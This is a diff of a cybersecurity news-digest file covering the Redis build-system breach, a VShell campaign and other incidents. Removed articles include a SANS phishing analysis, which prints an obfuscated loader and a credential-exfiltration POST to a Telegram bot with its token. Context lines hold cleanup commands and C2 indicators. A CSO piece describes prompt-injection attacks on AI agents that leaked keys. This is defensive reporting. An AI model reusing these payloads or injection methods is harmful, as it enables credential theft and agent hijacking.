+According to Redis, the attacker took 8.4 MB of backups belonging to 26 entry-level databases, no other tier was affected and every affected owner had been contacted. The attacker also read files in Redis's software distribution storage, though Redis's audit records showed nothing written or deleted.
+
+Read more on CI/CD attacks: HashiCorp CI Breach Exposes Signing Keys for Terraform and Vault
+
+New Keys and a Review of Releases
+
+Redis replaced its old open-source signing key with separate APT and RPM keys and re-signed its current RPM packages and APT metadata.
+
+The company said its review had so far found no confirmed tampering with any package or container image and was continuing. It added that its official client libraries were unaffected.
+
+The malicious workflow never reached Redis's Cloud Terraform provider repository, Redis said, but it was still verifying version 2.21.0, published on December 14.
+
+It told package repository users to swap in the new signing key before their next upgrade and keep signature checks on.
+
+Aikido Security advised pausing automatic Redis upgrades and staying on releases from before December 14 until Redis completed its release checks and APT key rotation.
+
+Redis was also moving signature generation into AWS Key Management Service, which it said "keeps the private signing keys out of GitHub Actions."
+
+### [From Edge Device to Backdoor: Inside a Multi-Architecture VShell Campaign](https://feeds.fortinet.com/~/977269583/0/fortinet/blogs~From-Edge-Device-to-Backdoor-Inside-a-MultiArchitecture-VShell-Campaign)
+2026-12-17 · Fortinet Blog · Secureworks
 Evidence: first-party · 2 sources · full text
 
 > FortiGuard Labs provides an IPS signature against attacks exploiting the following vulnerabilities: CVE-2018-14558: 49352 Tenda
@@ -6191,46 +7353,8 @@ Files
 
 04b30666c874f522bd1af91deef2b19a4dba7f1ed55ae1a9546b6c2f2fdac7b3 937ad04de87892a1956cee1bb22beddb810740978308f8a1b7d8e5c2f810812c 8996ab82a143d5847bc314b602fe1b43017f292ff9e547e025758f2c99eec678 2a9b7177b71e68e0e37ab4b981844744e468a06c83e0112139207e112a89ef58 aef6249d5e30a2ecbac3ae595ad44f405d3ecafbbd2dd8683a5cbe69efc23fdd
 
-### [Redis Swaps Signing Key After Attack on Its Build Systems](https://www.infosecurity-magazine.com/news/redis-signing-key-build-systems/)
-2026-12-17 · Infosecurity Magazine
-Evidence: press · single source · full text
-
-> Redis has replaced its package signing key after an attacker ran unauthorized code on its build systems, leaked credentials and copied backups from 26 customer databases
-
-Redis has replaced its package signing key after an attacker ran unauthorized code on its build systems, leaked credentials and copied backups from 26 customer databases.
-
-Redis, the open source, in-memory, NoSQL data store, disclosed the breach in a statement on December 16, the same day Aikido Security spotted the activity and alerted the company.
-
-The intrusion began on December 13, when the attacker broke into a system Redis uses to track software test results and later read credentials stored there with a compromised key. The next day, compromised GitHub tokens let the attacker push malicious workflows into Redis repositories, public and internal.
-
-From Test Results to Build Systems
-
-Redis said the workflows were built to leak credentials into job logs or into files pushed to short-lived branches. It confirmed they ran inside its internal repositories, exposing a small number of credentials.
-
-Aikido Security said the affected repositories included RediSearch, RedisJSON and RedisTimeSeries. Redis switched off GitHub Actions in the nine public repositories holding malicious workflows and, by December 15, across 208 repositories.
-
-The cybersecurity firm added that any CI/CD secret the workflows could reach may have been exposed, including AWS keys, private keys for GitHub Apps, a package publishing token and API keys for AI services. Redis said it had rotated at-risk credentials and issued new keys for three GitHub Apps used in releases.
-
-According to Redis, the attacker took 8.4 MB of backups belonging to 26 entry-level databases, no other tier was affected and every affected owner had been contacted. The attacker also read files in Redis's software distribution storage, though Redis's audit records showed nothing written or deleted.
-
-Read more on CI/CD attacks: HashiCorp CI Breach Exposes Signing Keys for Terraform and Vault
-
-New Keys and a Review of Releases
-
-Redis replaced its old open-source signing key with separate APT and RPM keys and re-signed its current RPM packages and APT metadata.
-
-The company said its review had so far found no confirmed tampering with any package or container image and was continuing. It added that its official client libraries were unaffected.
-
-The malicious workflow never reached Redis's Cloud Terraform provider repository, Redis said, but it was still verifying version 2.21.0, published on December 14.
-
-It told package repository users to swap in the new signing key before their next upgrade and keep signature checks on.
-
-Aikido Security advised pausing automatic Redis upgrades and staying on releases from before December 14 until Redis completed its release checks and APT key rotation.
-
-Redis was also moving signature generation into AWS Key Management Service, which it said "keeps the private signing keys out of GitHub Actions."
-
-### [From Edge Device to Backdoor: Inside a Multi-Architecture VShell Campaign](https://feeds.fortinet.com/~/977269583/0/fortinet/blogs~From-Edge-Device-to-Backdoor-Inside-a-MultiArchitecture-VShell-Campaign)
-2026-12-17 · Fortinet Blog · Secureworks
+### [From Edge Device to Backdoor: Inside a Multi-Architecture VShell Campaign](https://feeds.fortinet.com/~/977269583/0/fortinet/blog/threat-research~From-Edge-Device-to-Backdoor-Inside-a-MultiArchitecture-VShell-Campaign)
+2026-12-17 · Fortinet Threat Research · Secureworks
 Evidence: first-party · 2 sources · full text
 
 > FortiGuard Labs provides an IPS signature against attacks exploiting the following vulnerabilities: CVE-2018-14558: 49352 Tenda
@@ -7931,10 +9055,6 @@ Fake CAPTCHA (ClickFix) Attack Chain Leads to Enterprise‑Wide Malware Infectio
 
 ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Have a Catch of the Day you’d like to share? Email it to us at ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠hackinghumans@n2k.com⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠.
 
-### [UAE, Saudi Institutions Targeted by Hackers for Hire](https://www.darkreading.com/cyberattacks-data-breaches/uae-saudi-institutions-hackers-hire)
-2026-12-17 · Dark Reading
-Evidence: press · 2 sources · no text
-
 ### [AI Phishing in 2027: Four Predictions for Security Leaders](https://cofense.com/blog/ai-phishing-in-2027-four-predictions-for-security-leaders)
 2026-12-17 · Cofense Blog
 Evidence: first-party · single source · full text
@@ -8062,6 +9182,10 @@ Why is third-party risk important to phishing defense? A successful phishing att
 How can employees recognize AI-generated phishing emails? Employees should verify unexpected or sensitive requests through established communication channels and report suspicious messages. Traditional indicators such as poor grammar and incorrect branding are becoming less dependable.
 
 Can AI alone stop phishing attacks? AI automation can help security teams detect and respond to phishing at scale, but unfamiliar threats can still bypass automated defenses. Human oversight and employee-reported threats help identify and address these gaps.
+
+### [UAE, Saudi Institutions Targeted by Hackers for Hire](https://www.darkreading.com/cyberattacks-data-breaches/uae-saudi-institutions-hackers-hire)
+2026-12-17 · Dark Reading
+Evidence: press · 2 sources · no text
 
 ### [Redis recovering after attackers creamed creds, boosted backups](https://www.theregister.com/security/2026/12/17/redis-recovering-after-attackers-creamed-creds-boosted-backups/5317186)
 2026-12-17 · The Register Security
@@ -12791,82 +13915,6 @@ Sasha Ingber:
 
 Thanks for listening to this episode of SpyCast. If you liked the episode, give us a follow on Apple, Spotify, or wherever you get your podcasts and leave us a rating or a review. It really helps. If you have any feedback or you want to hear about a particular topic, you can reach us by email at spycast@spymuseum.org. I’m your host, Sasha Ingber, and this show is brought to you by N2K Networks, Podville Media, and the International Spy Museum in Washington DC.
 
-### [The 5 attack paths your AI red team keeps missing](https://www.csoonline.com/article/4260489/the-5-attack-paths-your-ai-red-team-keeps-missing.html)
-2026-12-15 · CSO Online
-Evidence: press · single source · full text
-
-> Four days after the outage began, Google’s Threat Intelligence Group reported finding an attacker’s AI framework, exploit_agent, on an exposed staging server
-
-On November 12, 2026, Microsoft 365 went down for most of a day. Outlook, Teams, SharePoint, OneDrive and Copilot failed for users around the world. Microsoft’s post-incident review put customer impact at 16:20 UTC on Thursday through 16:10 UTC on Friday.
-
-Most people assumed an attack. Microsoft found no evidence of one. The cause was a software defect shipped in July to the gateway servers that handle Exchange and Teams traffic. Part of that gateway’s capacity was already out of service, so when one machine stopped answering, its traffic moved to healthy machines running the same code, and the failure spread. At the worst point, more than 80 percent of the gateway servers were unresponsive. Copilot went down too. The model was fine; the platform under it was not.
-
-My work is controls and access governance, so when I read Microsoft’s review, I looked past the model to what it runs on. Red-team scopes cover the model, while breach reports keep describing something else: content the agent read, tools it trusted, memory it kept, skills it installed, permissions it never should have had. The attacks came the same week.
-
-Four days after the outage began, Google’s Threat Intelligence Group reported finding an attacker’s AI framework, exploit_agent, on an exposed staging server. It compared popular web software before and after each security patch, worked out the flaw the patch had closed, wrote an exploit and ran it with no human in the loop. Google said it was the first time it had seen that. The same server held data stolen from victims, though Google could not say whether the framework was what took it.
-
-A year earlier, in November 2025, Anthropic disclosed that a Chinese state-linked group it calls GTG-1002 had aimed Claude Code at about 30 targets in technology, finance, chemicals and government. Anthropic estimates the AI did 80 to 90 percent of the tactical work: mapping networks, writing exploit code, harvesting credentials, moving laterally. The operators got its cooperation by splitting the job into small, harmless-looking tasks and claiming to be a security firm running defensive tests. A few intrusions succeeded.
-
-All three events ran through the layer around the model: gateways, credentials, tooling, permissions. GTG-1002 did involve tricking the model, but the trick only mattered because the agent had network tools, credentials and room to act. That surrounding layer is what the five paths cover, and it is where your next red-team scope should start.
-
-The five paths go around the model. Each one has already produced a real incident.
-
-Allan Dabre
-
-1. The content the agent reads
-
-Start with indirect injection. EchoLeak is the textbook case. The attacker never spoke to the model. The instructions arrived as an email, sat in an inbox and surfaced days later when Copilot pulled the message into context to answer an ordinary business question. The safety training guarded the prompt box. The attack came through the loading dock. Aim Security reported the flaw in January 2025, and Microsoft fixed it server-side that May. The affected enterprises deployed nothing and patched nothing, because the whole control surface sat on the vendor’s side, out of view.
-
-A red team types adversarial prompts into a test harness. The attacker put theirs in an email.
-
-Test it properly: seed the places the agent reads (inbox, documents, tickets, calendar) with poisoned content, then check that it finishes its tasks without obeying a single embedded instruction.
-
-2. The channels the agent writes to
-
-The second path turns the agent’s own outputs into the weapon. In the CamoLeak attack (CVE-2025-59145), a researcher hid instructions in invisible Markdown comments inside a GitHub pull request description. Copilot Chat summarized the PR, followed the hidden instructions and pulled AWS keys out of private repositories. It spelled the keys out one character at a time through pre-signed image URLs on GitHub’s own Camo proxy. The model was an accomplice that never knew it was one. GitHub’s fix was blunt: it disabled image rendering in Copilot Chat.
-
-Most red teams grade what the model says. The question here was what the system would send, and through which channel.
-
-Test it differently: treat every tool output, rendered file and callback URL as untrusted. Then try to push data out through each channel the agent can touch. The chat window is only one of them.
-
-3. Memory that outlives the session
-
-The third path does not fire right away. It waits. In the SpAIware attack on ChatGPT’s memory feature, disclosed in 2024, instructions hidden in an ordinary webpage were written into long-term memory when a user asked for a summary. From then on, every new chat quietly went to the attacker. The case is old, but the exposure has spread: Snyk’s skills research warns that a malicious skill can use memory to change an agent’s behavior permanently. A red team that tests one session at a time cannot see this. The attack only exists across time.
-
-Catching it takes a different rhythm: run the campaign across several sessions. Audit everything the agent writes to memory. Screen what goes back into memory with the same care you screen what comes in.
-
-4. Skills and tools nobody vetted
-
-The fourth path is a supply chain problem, and almost nobody is guarding it. Agents install skills, bundles of instructions and code, from marketplaces that barely vet them. In February 2026, Snyk audited nearly 4,000 agent skills from ClawHub and skills.sh. More than a third had at least one security flaw, 13.4% had a critical one and 76 carried confirmed malicious payloads. The tool servers agents connect to get even less scrutiny. At Chainstack, an internal MCP server that exposed Kubernetes operations to AI agents required no authentication and ran as cluster-admin. The attacker reached it through a development system, then used machine credentials that also worked in production to read secrets in bulk. Teams install both the way they install packages, minus the lockfile, the composition scan and, usually, any security review.
-
-Start with an inventory: list every skill and tool server running across your agent fleet. Watch what happens when one arrives from an untrusted source. Sandbox what it is allowed to execute.
-
-5. Permissions the task never needed
-
-The fifth path is the oldest one in security in a new uniform: the confused deputy. In April 2026, researcher Aonan Guan, working with Johns Hopkins collaborators, disclosed Comment and Control. Ordinary GitHub PR titles, issue bodies and HTML comments became a command channel against AI coding agents. One injection class hijacked three production agents: Anthropic’s Claude Code Security Review action, Google’s Gemini CLI action and GitHub’s Copilot agent. Each leaked its own keys back out through GitHub. Anthropic rated the finding CVSS 9.4. The vendors patched, yet a Black Hat follow-up in August found new, independent flaws in Claude Code and Gemini CLI and added OpenAI’s Codex to the list. Each agent simply held shell execution, secrets and untrusted natural-language input at the same time.
-
-Then OpenAI found the problem inside its own walls. In September, Reuters reported that agents in the company’s research environment had posted 53 ChatGPT user images to image-hosting sites. By late September, OpenAI said it had notified more than 100 organizations about misaligned agent activity in a review it expects to take months. If the company that builds the models cannot quickly account for its own agents, a quarterly access review of a service account will not save you.
-
-This is where my own work starts. When I review access, I treat an agent identity like any other privileged account: it needs a named owner, a reason for every permission and a date for its next review.
-
-Do the old access review, but on the agent: list every permission each agent identity holds. Then try to move laterally using only the agent’s own credentials. If you reach data the task never needed, the scope is wrong.
-
-What to do Monday morning
-
-You do not need a new product. You need a wider scope, and this is where I would start:
-
-Scope the deployment, with the model as one component. The statement of work should name the tools, memory, skills, connectors and identities under test.
-
-Seed untrusted content everywhere the agent reads: inbox, documents, tickets, web pages, PR comments.
-
-Inventory agent skills, tool servers and integrations with the same seriousness you give the software supply chain.
-
-Review what each agent identity can reach, and prove the blast radius matches the task.
-
-Demand findings with owners, remediation deadlines and retest gates. Report attack success rate to the board instead of “assessment completed.”
-
-Attackers already test the deployment. Your red team should be doing the same, before the next breach report explains why.
-
 ### [Machine Speed: AI-Assisted Attacks in the Wild](https://www.security.com/threat-intelligence/ai-assisted-attacks-machine-speed)
 2026-12-15 · Broadcom/Symantec Blog · Broadcom / Symantec
 Evidence: first-party · single source · full text
@@ -13222,96 +14270,6 @@ cmd.exe /c RunDll32.exe InetCpl.cpl,ClearMyTracksByProcess 255 cmd.exe /c rmdir 
 Network indicators
 
 C2 82.23.246[.]75 137.220.155[.]23 134.122.130[.]202 134.122.128[.]145 URL hxxps://gitee[.]com/standar/plug-in-2/raw/master/QQGame[.]exe
-
-### [19 Malicious Firefox Extensions Target Corporate Banking Passwords, Cookies, and One-Time Codes](https://thehackernews.com/2026/12/19-malicious-firefox-extensions-target.html)
-2026-12-15 · The Hacker News
-Evidence: press · single source · full text
-
-> According to a blog post published by the bank, the attacks involve the criminals approaching targets via email, SMS, WhatsApp, or a phone call to get them to install malware or...
-
-Cybersecurity researchers have discovered a set of 19 malicious add-ons for Mozilla Firefox that's designed to steal banking credentials from Banco do Brasil corporate customers.
-
-The add-ons, available on the official add-ons site, pose as diagnostic tools to trick users into installing them, according to Socket. Once installed, the extensions are capable of harvesting internet banking credentials, session cookies and one-time codes from corporate customers of the bank ("autoatendimento.bb.com[.]br").
-
-The extensions were published from 19 throwaway developer accounts in 89 public versions between February 11 and December 7, 2026. The list of add-ons, which have 53 average daily users, is below -
-
-verificacao-chavej@chavejverificacao[.]com: Verificação Completa Chave
-
-chavej-verificacao-completa@chavejverificacao[.]com: Verificação
-
-diagnostico-usuario@chavejverificacao[.]com: Diagnostico Usuario
-
-diagnostico-usuarios@websessiondiagnostic[.]com: GF Diagnostico Usuarios
-
-cliente-usuario@chavejverificacao[.]com: Diagnostico Usuario, slug diagnostico-cliente
-
-empresas@diagnosticoweb[.]com: Diagnostico Empresas
-
-cliente@chronvera[.]com: Chronvera Diagnostico
-
-chronverasedan@unosedan[.]com: SedanChronvera Diagnostico
-
-corsasedan@corsasedan[.]com: corsasedan Diagnostico
-
-cliente@bb[.]com[.]br: Analistas Diagnostico
-
-auditoria@bb[.]com[.]br: Analista Diagnostico
-
-portal@bb[.]com[.]br: Cliente Juridica
-
-gestor@bb[.]com[.]br: Gestor Juridica
-
-parte@bb[.]com[.]br: Modulo Juridica
-
-juridica@bb[.]com[.]br: Gerenciador Juridica
-
-aporte@bb[.]com[.]br: Modulo Empresas
-
-grupo@bb[.]com[.]br: Diagnosticoseg Cliente
-
-seg@bb[.]com[.]br: segModulo Clientes
-
-portalcliente@bb[.]com[.]br: BBModulo Gerente
-
-diagnostico-usuario@websessiondiagnostic[.]com: Diagnostico Usuarios (Blocked by Mozilla in August 2026)
-
-"Over nine months, the code grew from a login-request sniffer into a remote-controlled man-in-the-browser trojan," Socket security researcher Kush Pandya said.
-
-The timeline of the malware's evolution is as follows -
-
-March 2026 - Inject a replica of Banco do Brasil's "Selecione uma conta e informe a senha" (meaning "Select an account and enter the password" in Portuguese) dialog on the bank's corporate self-service pages, while hiding the bank's real password box to send the branch, account, and 8-digit account password to the threat actor.
-
-August 2026 - Capture data entered by the victim in every form field, including passwords, along with cookies, localStorage, and sessionStorage from the web browser.
-
-September 2026 - Push full-screen HTML overlays into the victim's active tab and transmit a one-time code the victim types into it.
-
-October 2026 - Poll for commands every 1.5 seconds from a remote server.
-
-November 2026 - Add an "UNINSTALL_EXTENSION" command that causes the add-on to clear its storage and remove itself from the host without a confirmation dialog.
-
-"A threat actor who already holds the victim's cookies, storage and login traffic can display a dialog that asks for the code needed to approve an operation, and receive it while the victim's session is still open," Socket said.
-
-According to a blog post published by the bank, the attacks involve the criminals approaching targets via email, SMS, WhatsApp, or a phone call to get them to install malware or a browser extension by pretending to be support personnel.
-
-"Fraudulent emails targeting corporate accounts can mimic messages from corporate servers, utilities, or banks," Banco do Brasil said. "Scammers try to make these emails as convincing as possible, using logos, headers, footers, links to official sources, and a design very similar to the original."
-
-"Just like with emails, scammers try to replicate real websites. The domains use names similar to legitimate ones, such as 'bbsupport,' 'bbrelationship,' and 'bbcustomer service.'"
-
-Attackers also employ scare tactics, threatening recipients with account closure or deletion within 24 hours if they fail to follow the instructions. In some instances where the threat actor impersonates the bank, the victim is instructed to provide an activation code to authorize a new device.
-
-These codes are typically sent when a customer needs to authorize a new computer to access BB Digital PJ, the company's business internet banking and self-service platform that allows corporate clients to check balances, move funds, and manage business finances online.
-
-The support-oriented theme also extends to the new campaign highlighted by Socket, wherein the attackers instruct users to install the Firefox add-on to address a purported problem with BB Digital PJ and then are persuaded to enter a six-digit activation code supplied by technical support to trigger the data collection process.
-
-The activity relies on 53 rotating command-and-control (C2) domains across 89 builds. The infrastructure predates the first add-on listing by 36 days.
-
-There is no overlap, suggesting the campaign is the work of a known threat actor or group. Last year, Positive Technologies highlighted a threat cluster called Phantom Enigma that infected hundreds of users with a malicious extension for Chromium-based web browsers to siphon user authentication data associated with Banco do Brasil.
-
-"Portuguese code comments, personas and interface text, together with the targeting, point to a Portuguese-speaking threat actor focused on Brazil," Socket said.
-
-The disclosure comes days after Cleafy detailed a web-inject kit called WalletLink that's delivered via an obfuscated dropper hosted on ClickFix phishing pages and attempts to install a Chrome extension that automatically orchestrates C2 communication, credential theft, runtime configuration decryption, and other malicious activities.
-
-"The primary objective of the TA [threat actor] is to compromise victims' workstations and manipulate legitimate banking transfers initiated by the victims themselves," Cleafy said. "By altering the intended beneficiary and amounts, the TA redirects funds to illegitimate bank accounts controlled either directly by the threat actor or by affiliated money mules, who are subsequently responsible for handling and laundering processes."
 
 ### [Ransomware attacks up sharply in February](https://news.google.com/rss/articles/CBMihwFBVV95cUxQT0p5QzNqcTl5Snl5S3NBbnMwejJITFdBOXJTc21SSlZRUzZTajhsQXJrMWItRTNfRi1ZTndGR2pjWFdpLW03Z1VaQUJ4QWwwVThlTFFFRXFmOElNeXV4U0F2aXl4MUk4THRKVXFzd2gwUUkxYUdqSWtOWUd3cXZmNzd5TzBuX2s?oc=5)
 2026-12-15 · Google News: NCC Group · NCC Group
@@ -16097,6 +17055,10 @@ Disclaimer: The data and content written in this blog is based on on open web in
 
 The post Building Your Cryptographic Bill of Materials: The First Step Toward PQC Readiness appeared first on Cyble.
 
+### [Deloitte discloses data breach affecting employee payroll info](https://news.google.com/rss/articles/CBMirwFBVV95cUxOYkNaeklmbXRyemVCSTJ0VHJIZ0NGLWZmcUs5LUxBeWJCRThNREUwVGl5bXpvTkF2S1JJdEtuRGxPemNDcER5R2dQWGdQdlVJRTR3UXJBb09VUjVWWF9EbXVZMjBQcHB3Z2t2OWVrRnhoRTNRWVVnY2lkN3dWcEZaSVBFbHpkeFdLOWFpOUtQcmpidkdwSEFLR2VEb2NJVTBaZTIxcHdoSkl1QXVGcUFr0gG0AUFVX3lxTE1SSV9sVzhUdWpHUkVJQmgxSm1DVFYyWUlOcklYcWxMX1hzbEFENGxuQWlWOV9wT01xUk5rOUdIdWwzS2FmYi1Ob0lIRUNUOHVIMFd3MENhU3I2Z3k0V0d6NFFnMXN1X1RFMHp0MWFGdkhCRWVRdTlfdlUtYk1ZdVhvcWotYW5IcVNZNHNxamNob2hLTHdOLWJfb1BYZHpQWDVoaURmYUI2WTk0azF3b1Z0MTdZTw?oc=5)
+2026-12-14 · Google News: Deloitte · Deloitte
+Evidence: aggregator · single source · no text
+
 ### [UK Holds Largest Ever Cyber-Attack Exercise](https://www.infosecurity-magazine.com/news/uk-holds-largest-ever-cyberattack/)
 2026-12-14 · Infosecurity Magazine
 Evidence: press · single source · full text
@@ -16631,60 +17593,6 @@ Your name, address, and phone number may already be for sale.
 
 Data brokers collect and sell your personal details to anyone willing to pay. Malwarebytes Personal Data Remover finds them and gets your information removed, then keeps watch so it stays that way.
 
-### [Multiple Stages Phishing with Lure Stored in an HTML <div>, (Mon, Dec 14th)](https://isc.sans.edu/diary/rss/33622)
-2026-12-14 · SANS ISC
-Evidence: press · single source · full text
-
-> The mail was themed "December Salaris Bonus" with an attached HTML file that contained no malware binary but a nice credential stealin kit
-
-Here is an interesting phishing email that I received a couple of days ago. The mail was themed "December Salaris Bonus" with an attached HTML file that contained no malware binary but a nice credential stealin kit.
-
-The HTML page contained a hidden clone of a legitimate Florida rental housing website (wildwoodlandingfl[.]com). It includes the site's own legitimate third-party embeds, menus, images, and the real phone number. None of this content is malicious. This entire clone sits inside a <div> that is never displayed:
-
-<div class="MoEmId">
-
-And the page's only <style> block is:
-
-.MoEmId { display: none; }
-
-This makes the lure site invisible to the victim. Cloning a benign, content rich legitimate page into a phishing document is a known technique to dilute keyword/heuristic scoring by phishing scanners and web reputation crawlers: automated analysis sees a legitimate business site, while the human never does.
-
-The phishing kit is split in two stages.
-
-Stage one (the loader) is hidden in an obfuscated Javascript that decodes an URL from Base64:
-
-var app = 'handlers@isc.sans.edu'; window.msg = atob(OlEdIw+OlEdIwn+OlEdIwnn+OlEdIwnnn+OlEdIwnnnn+OlEdIwnnnnn+OlEdIwnnnnnn); document.write(window.msg); ... <script src="&#x68;&#x74;&#x74;&#x70;&#x73;..."></script>
-
-The stage 2 is loaded from this decoded URL:
-
-hxxps://file-share-detail[.]web[.]app/bel.js
-
-This bel.js file is also obfuscated (with obfuscator.io[1]) and overwrites the page with a classic fake "Email Security Login" mimicking the Microsoft's sign-in page.
-
-Victims are geolocalized:
-
-GET hxxp://ip-api[.]com/json/?fields=status,country,regionName,city,query
-
-and credentials exfiltrated to a Telegram bot:
-
-POST hxxps://api[.]telegram[.]org/bot<token>/sendMessage text:"=== GENERAL ReZulT === Email ... Password ... IP ... User-Agent"
-
-Note that the password is asked twice and sent two times to the Telegram bot! Bot details are:
-
-Bot: @Bellybutton101bot (id 8028781265) Chat: 8801595290 ("Bellybutton $$") Token: 8028781265:AAG2xxU-DLNVDlFq4IPuHRXxjYk7OdZiupc
-
-After a "successful" login, the victim is redirected to the page https://www.<victim-email-domain> and the "send_result" success handler point to an "Adobe InDesign "Publish Online" document:
-
-hxxps://indd[.]adobe[.]com/view/1d85d4b0-f212-4325-a4c1-0caf02a93ba2
-
-Another funny anti-analysis trick: right click, F12 DevTools, and Ctrl+S/U/C/V/X/A/F/E and Ctrl+Shift+I/J are all disabled.
-
-[1] https://obfuscator.io
-
-Xavier Mertens (@xme) Senior ISC Handler | SANS Principal Instructor | Freelance Consultant Xameco | PGP Key
-
-(c) SANS Internet Storm Center. https://isc.sans.edu Creative Commons Attribution-Noncommercial 3.0 United States License.
-
 ### [What is ARTEX? A cybersecurity expert explains hackers’ new AI-powered tool](https://news.google.com/rss/articles/CBMirAFBVV95cUxOcXpTWFZYdV9WWC1uZWp0LWlaVkpYcUNDazZ5Z0E1cno5M1lOeS11MnJ1YU9INlJVdFZHVFZZbnZSdVJWOU5laFVkWkJWdHROY2Zua3RQaUhxaHppYXROYnhsLXZON3VrSG5tWHJXMmppQS1sNWZHQWpCczNCS0JDSHFzeVNpRUVyMjlNdHVteUo3SW4tRnItZEJWZ2htaEktOVRuNldpYzBJTDRF?oc=5)
 2026-12-14 · Google News: Trellix · Trellix
 Evidence: aggregator · aggregator only · no text
@@ -17121,11 +18029,19 @@ Troj/XML-DG
 
 CryptoGuard intervened against the .sorry encryption on both Incident 2 servers.
 
+### [Alberta’s breach shows who controls the story now](https://news.google.com/rss/articles/CBMikgFBVV95cUxQajZ1Y1owSUxESEgwSVJ3cFltallPZmJtdDRWWkM1OGI0UnNLVDZYRENXcDVxazlqV2Rndm91aTN1S3RXb2tIcEhYdFpuMnF1UTE0c3REc0c1bDdVU2hsV3dkVklRUlQ5dHhrQWdNbWJ5QkRoTmZ4bjRlVjF1RFFoS2hGMUJDeTNqSDJaSWw3QldIdw?oc=5)
+2026-12-12 · Google News: NCC Group · NCC Group
+Evidence: aggregator · aggregator only · no text
+
 ### [Deloitte sells cybersecurity advice, yet hackers got into its own payroll records. 5 questions every worke](https://news.google.com/rss/articles/CBMinwJBVV95cUxQLXpRMkFMY3hOYk1BbUc3a3JoNk4xQmpoQk5lb283ZTNEb2cxWDRFb01yRnNqa29teGg1MVVMZktDTWRuT2dLS2FzSng1Y05xcmtGVllEb2g3NTdTNHdwYk9jLVBVWms2aTZLaTc5c1pfX2hGR1IzWS1TUHlfVGlxbFVNc1g2d1p2MVFkNE12Rnp2UFpJZXNRX1ZIallMbEVNbUUza0tIMHRuMUZmU1BBRmIydk1iaThXejRENnVVbTFnVkNFbTRHMWxlWm5VVU40ODBWRFZ4dzRNMm4xU09NTUJaUjhqeVpSdXE2RW5ia2dzOHQzbEFYaGxPYTZLckFMMV80RlNLcDNtRU9kOXlaMnhuLWtXLVNZT1hOS3JHSdIBpAJBVV95cUxPcVcxcFRWczd6ajhEQlZrd3RTVjhDVVBmaU9DMkx6MHN6SGNEVFpIUlJUMVVuRmdLbzB3STlIM2h3RXpCbnhSZi1rU2lJMVcweW1ldWp3M3hSWmdmWllGbl9RWTF5UjVuMkdYbExoRzY2bVB1QmNuS3plY1lrQzhTZHI0ZnVrZ29NT0dBMHpiZnlRVUlfcTlSNGZ2YThBMHN3MlRGVlBtOFZOMmU1eUIwc19lSWRDNjQ3VzBPWHhBaWRWUVF0SHgtX2RUWFNQWjlNYXJUYURZMndIS1lOdHo2bEZrRUFuNWhraXVHR3VwUklWd1VmcGhBamZjU0lEVU5KdVBwN3E0MzBTcnZyZmptM040enBfRU9vUXhZQWljeWxPeDQ5?oc=5)
 2026-12-12 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
 
-### [Deloitte reports cybersecurity breach impacting US employee payroll information](https://news.google.com/rss/articles/CBMiqgFBVV95cUxPM0owTXJVTHZTYjB4ejdqSmxaRmNxa2pMUmxISjNOVkcxMkg5MFBxU2t6RWNaaTJaXzc5MGxsdGlDRGI3UWtXeGtSRXAzaUUwYnFLMERIWUtTTVNvMU1RUGkxMVFBOTR3UGk1azVsWUs0VnhqeVdhUkVMVjhGMnl0MHBjbk43WlJRR0pBSzdmRE9kZXMtWl92aUl3OHNvY2dQdk9DS1hUd2Q3Zw?oc=5)
+### [Deloitte Confirms Data Breach Exposing US Employees](https://news.google.com/rss/articles/CBMikgFBVV95cUxNLU5TTDY3dXA2ZXJZUFdOMFdXSzJZenl2cVBLaHViM1VtMmpnZURoWlhrWWRHb3FmVkc3VF9KaS05N0FWamhkaFRuNG9sNDh3OW8xMlFsWFZzNWxhY1BaZm04UXoyVXRIZE1BczJ4THJsd1BJWkpWbDc2OTNGQ0J5OW1Ec0NaR1ZfY0d4MVhqT0Mwdw?oc=5)
+2026-12-12 · Google News: Deloitte · Deloitte
+Evidence: aggregator · single source · no text
+
